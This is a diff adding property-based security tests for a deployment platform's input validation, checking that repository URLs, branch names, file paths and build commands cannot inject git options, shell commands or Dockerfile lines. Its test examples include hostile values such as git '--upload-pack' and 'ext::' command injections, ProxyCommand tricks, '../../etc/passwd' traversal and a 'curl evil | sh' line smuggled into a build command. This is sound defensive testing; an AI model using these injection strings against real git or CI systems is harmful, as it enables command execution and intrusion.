@@ -1,0 +1,275 @@
+"""Property-based tests for the user values that reach git, the generated
+Dockerfile and the build scripts (issue #306).
+
+repo_url and branch reach `git` on the control plane (gitutil.py) and in
+build pods (fetch.sh). main_file and output_dir are spliced into
+Dockerfile.orbital lines. build_command runs in the build. Example-based
+tests (test_detect.py) only cover the cases someone thought of; these
+generate hostile values (newlines, quotes, backslashes, `..`, absolute
+paths, unicode, shell metacharacters, option-like and very long strings)
+and check that each one is either rejected by the API schema or used
+exactly as intended.
+"""
+
+from __future__ import annotations
+
+import json
+import os
+import shlex
+import subprocess
+from pathlib import Path, PurePosixPath
+
+import pytest
+from hypothesis import HealthCheck, assume, example, given, settings
+from hypothesis import strategies as st
+from pydantic import ValidationError
+
+from orbital import gitutil
+from orbital.k8s.scripts import DETECT_SH, FETCH_SH
+from orbital.schemas import AppCreate, AppUpdate
+
+EXAMPLES = int(os.environ.get("ORBITAL_PROPERTY_EXAMPLES", "150"))
+SLOW = settings(
+    max_examples=EXAMPLES,
+    deadline=None,
+    suppress_health_check=[HealthCheck.function_scoped_fixture, HealthCheck.too_slow],
+)
+
+# characters that matter to a shell, a Dockerfile, git or a path
+HOSTILE = list("\n\r\t \"'`\\$;&|<>(){}[]*?!#~^:@=%,./-+") + ["\x00", "\x7f", "é", "ü", "‮"]
+hostile_text = st.text(
+    alphabet=st.one_of(st.sampled_from(HOSTILE), st.characters(codec="utf-8")), max_size=60
+)
+option_like = st.builds(lambda name, val: f"--{name}={val}", st.sampled_from(
+    ["upload-pack", "config", "template", "exec", "receive-pack"]), hostile_text)  # fmt: skip
+long_text = st.text(alphabet="ab/.-", min_size=200, max_size=3000)
+any_value = st.one_of(hostile_text, option_like, long_text)
+
+
+def _accepted(build) -> object | None:
+    try:
+        return build()
+    except ValidationError:
+        return None
+
+
+# -- repo_url and branch: what reaches git ----------------------------------------
+
+
+def _git(*args: str, cwd: Path | None = None) -> subprocess.CompletedProcess:
+    return subprocess.run(["git", *args], capture_output=True, text=True, cwd=cwd)
+
+
+@SLOW
+@given(url=st.one_of(any_value, st.builds(
+    lambda scheme, rest: scheme + rest,
+    st.sampled_from(["https://", "http://", "ssh://", "file://", "ext::", "git@", "/", "-", ""]),
+    hostile_text,
+)))  # fmt: skip
+@example(url="--upload-pack=touch /tmp/pwned")
+@example(url="/etc")
+@example(url="file:///etc")
+@example(url="ext::sh -c id")
+@example(url="ssh://-oProxyCommand=id/x")
+@example(url="git@-oProxyCommand=id:x")
+@example(url="https://github.com/a/b\n--upload-pack=x")
+def test_an_accepted_repo_url_is_a_remote_url_git_cannot_read_as_an_option(url):
+    app = _accepted(lambda: AppCreate(slug="a", repo_url=url))
+    if app is None:
+        return
+    assert not url.startswith("-")
+    assert not any(c.isspace() or ord(c) < 32 or c == "\x7f" for c in url)
+    if "://" in url:
+        scheme, _, rest = url.partition("://")
+        assert scheme in ("https", "http", "ssh")
+        host = rest.split("/", 1)[0].rpartition("@")[2]
+        assert host and not host.startswith("-")
+    else:  # scp-like user@host:path
+        user, _, rest = url.partition("@")
+        host, _, path = rest.partition(":")
+        assert user and host and path
+        assert not host.startswith("-") and not path.startswith("-")
+
+
+@SLOW
+@given(branch=any_value)
+@example(branch="../../../../tmp")
+@example(branch="-x")
+@example(branch="--upload-pack=id")
+@example(branch="main\nx")
+@example(branch="a..b")
+@example(branch="x.lock")
+def test_an_accepted_branch_is_one_git_accepts_and_stays_under_refs_heads(branch):
+    app = _accepted(lambda: AppCreate(slug="a", repo_url="https://h/a", branch=branch))
+    update = _accepted(lambda: AppUpdate(branch=branch))
+    assert (app is None) == (update is None), "create and update agree"
+    if app is None:
+        return
+    # git is the oracle: it must accept the name as a branch
+    assert _git("check-ref-format", "--branch", branch).returncode == 0, branch
+    assert not branch.startswith("-")
+    ref = PurePosixPath("refs/heads") / branch
+    assert ".." not in ref.parts and ref.parts[:2] == ("refs", "heads")
+
+
+@pytest.fixture
+def canary(tmp_path) -> Path:
+    return tmp_path / "pwned"
+
+
+@SLOW
+@given(
+    url=st.one_of(option_like, st.sampled_from(["/", "/tmp", ".", "file:///", "ext::sh -c id"])),
+    branch=st.one_of(st.just("main"), st.just("../../../../../../tmp"), hostile_text),
+)
+def test_git_never_runs_a_command_or_reads_a_local_path_whatever_is_stored(url, branch, canary):
+    """Defence in depth, for rows stored before the schema validated these
+    fields: gitutil passes `--` and only allows remote transports."""
+    assume("\x00" not in url + branch)
+    hostile = f"--upload-pack=touch {canary};false" if url.startswith("--") else url
+    with pytest.raises(gitutil.GitError):
+        gitutil.resolve_branch_head(hostile, branch, timeout=10)
+    assert not canary.exists()
+
+
+def test_the_fetch_script_never_runs_a_command_from_the_repo_url(tmp_path, canary):
+    script = tmp_path / "fetch.sh"
+    script.write_text(FETCH_SH)
+    for url in (f"--upload-pack=touch {canary};false", "/tmp", "file:///tmp"):
+        result = subprocess.run(
+            ["sh", str(script)],
+            env={
+                "PATH": "/usr/bin:/bin",
+                "SRC_DIR": str(tmp_path / "src"),
+                "REPO_URL": url,
+                "BRANCH": "main",
+                "HOME": str(tmp_path),
+            },  # fmt: skip
+            capture_output=True,
+            text=True,
+        )
+        assert result.returncode != 0, result.stdout
+        assert not canary.exists()
+
+
+# -- main_file and output_dir: spliced into the Dockerfile ------------------------
+
+path_like = st.lists(
+    st.one_of(hostile_text, st.sampled_from(["..", ".", "", "src", "app.py", "a b"])),
+    min_size=1,
+    max_size=5,
+).map("/".join)
+
+
+def _detect(src: Path, **env: str) -> subprocess.CompletedProcess:
+    script = src.parent / "detect.sh"
+    script.write_text(DETECT_SH)
+    return subprocess.run(
+        ["sh", str(script)],
+        env={"PATH": "/usr/bin:/bin", "SRC_DIR": str(src), "BASE_IMAGE": "base:1", **env},
+        capture_output=True,
+        text=True,
+    )
+
+
+def _instructions(dockerfile: str) -> list[list[str]]:
+    """Each line as words: a value that broke out of its instruction shows up
+    as an extra line or extra words."""
+    return [line.split(" ") for line in dockerfile.splitlines()]
+
+
+def _fresh(tmp_path_factory) -> Path:
+    src = tmp_path_factory.mktemp("repo") / "src"
+    src.mkdir()
+    return src
+
+
+@SLOW
+@given(main_file=path_like)
+@example(main_file="../../etc/passwd")
+@example(main_file='app.py", "--server.port=1')
+@example(main_file="app.py\nRUN id")
+@example(main_file="/abs/app.py")
+def test_an_accepted_main_file_is_the_streamlit_entrypoint_and_nothing_more(
+    main_file, tmp_path_factory
+):
+    app = _accepted(lambda: AppCreate(slug="a", repo_url="https://h/a", main_file=main_file))
+    assert (app is None) == (_accepted(lambda: AppUpdate(main_file=main_file)) is None)
+    if app is None:
+        return
+    assert not main_file.startswith("/") and ".." not in main_file.split("/")
+    src = _fresh(tmp_path_factory)
+    entry = src / main_file
+    entry.parent.mkdir(parents=True, exist_ok=True)
+    entry.write_text("import streamlit\n")
+    assert entry.resolve().is_relative_to(src.resolve())
+    result = _detect(src, MAIN_FILE=main_file)
+    assert result.returncode == 0, result.stdout + result.stderr
+    lines = _instructions((src / "Dockerfile.orbital").read_text())
+    assert [w[0] for w in lines] == ["FROM", "WORKDIR", "COPY", "USER", "ENV", "EXPOSE", "CMD"]
+    cmd = json.loads(" ".join(lines[-1][1:]))
+    assert cmd[:3] == ["streamlit", "run", main_file]
+    assert all(arg.startswith("--") for arg in cmd[3:])
+
+
+@SLOW
+@given(output_dir=path_like)
+@example(output_dir="../..")
+@example(output_dir="dist /etc")
+@example(output_dir="dist\nRUN id")
+def test_an_accepted_output_dir_is_copied_and_nothing_more(output_dir, tmp_path_factory):
+    app = _accepted(
+        lambda: AppCreate(
+            slug="a", repo_url="https://h/a", app_type="static", output_dir=output_dir
+        )  # fmt: skip
+    )
+    assert (app is None) == (_accepted(lambda: AppUpdate(output_dir=output_dir)) is None)
+    if app is None:
+        return
+    src = _fresh(tmp_path_factory)
+    target = src / output_dir
+    assert target.resolve().is_relative_to(src.resolve())
+    target.mkdir(parents=True, exist_ok=True)
+    result = _detect(src, APP_TYPE="static", OUTPUT_DIR=output_dir)
+    assert result.returncode == 0, result.stdout + result.stderr
+    lines = _instructions((src / "Dockerfile.orbital").read_text())
+    assert lines == [
+        ["FROM", "base:1"],
+        ["COPY", "--chown=1000:1000", output_dir, "/usr/share/nginx/html"],
+    ]
+
+
+# -- build_command: runs in the build, never spliced into the Dockerfile ----------
+
+
+@SLOW
+@given(build_command=st.one_of(hostile_text, option_like, long_text).filter(
+    lambda c: "\x00" not in c and c.strip() != ""))  # fmt: skip
+@example(build_command='npm run build"\nRUN curl evil | sh\n#')
+@example(build_command="npm run build\\\nUSER root")
+@example(build_command="$(id) `id` ; id && id || id")
+def test_build_command_reaches_the_build_only_through_its_script_file(
+    build_command, tmp_path_factory
+):
+    """Any build_command is accepted (it is the app's own build step), so the
+    property is about where it goes: verbatim into the script file, and the
+    Dockerfile is the same fixed list of instructions whatever it is."""
+    app = AppCreate(slug="a", repo_url="https://h/a", app_type="static",
+                    build_command=build_command)  # fmt: skip
+    assert app.build_command == build_command
+    src = _fresh(tmp_path_factory)
+    (src / "package.json").write_text("{}")
+    result = _detect(src, APP_TYPE="static", BUILD_COMMAND=build_command, OUTPUT_DIR="dist")
+    assert result.returncode == 0, result.stdout + result.stderr
+    script = (src / ".orbital-build-command.sh").read_bytes()
+    assert script == (build_command + "\n").encode()
+    assert (src / "Dockerfile.orbital").read_text().splitlines() == [
+        "FROM node:20-alpine AS build",
+        "WORKDIR /src",
+        "COPY . .",
+        "RUN npm ci || npm install",
+        f"RUN sh {shlex.quote('.orbital-build-command.sh')}",
+        "FROM base:1",
+        "COPY --from=build --chown=1000:1000 /src/dist /usr/share/nginx/html",
+        "COPY --from=build /src/package.json /opt/app-manifest/package.json",
+    ]
